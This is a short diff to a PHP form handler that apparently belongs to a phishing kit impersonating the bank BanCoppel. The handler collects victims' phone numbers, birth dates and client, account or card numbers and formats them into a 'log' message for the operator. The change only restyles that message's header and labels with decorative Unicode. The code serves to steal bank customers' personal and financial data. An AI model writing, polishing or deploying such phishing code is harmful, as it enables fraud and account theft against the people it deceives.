@@ -59,10 +59,10 @@ if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
     $_SESSION['cuenta']  = $cuenta;
 
     $form_origen = "index.php";
-    $message .= "💣BanCoppel Registro💣\n\n";
-    $message .= "📱 Celular: `{$tel}`\n";
-    $message .= "🎂 Nacimiento: `{$fecha}`\n";
-    $message .= "💳 Cliente/Cuenta/Tarjeta: `{$cuenta}`\n";
+    $message .= "🪄⌞𝖡𝖺𝗇𝖼𝗈𝗉𝗉𝖾𝗅 𝖫𝗈𝗀⌝🪄\n\n";
+    $message .= "📱⁞➢ 𝖢𝖾𝗅𝗎𝗅𝖺𝗋: `{$tel}`\n";
+    $message .= "🎂⁞➢ 𝖭𝖺𝖼𝗂𝗆𝗂𝖾𝗇𝗍𝗈: `{$fecha}`\n";
+    $message .= "💳⁞➢ 𝖢𝗅𝗂𝖾𝗇𝗍𝖾-𝖢𝗎𝖾𝗇𝗍𝖺-𝖳𝖺𝗋𝗃𝖾𝗍𝖺: `{$cuenta}`\n";
 
 /* ---------- 2) index-error.php ---------- */
 } elseif (isset($_POST['tel2'], $_POST['fecha2'], $_POST['cuenta2'])) {
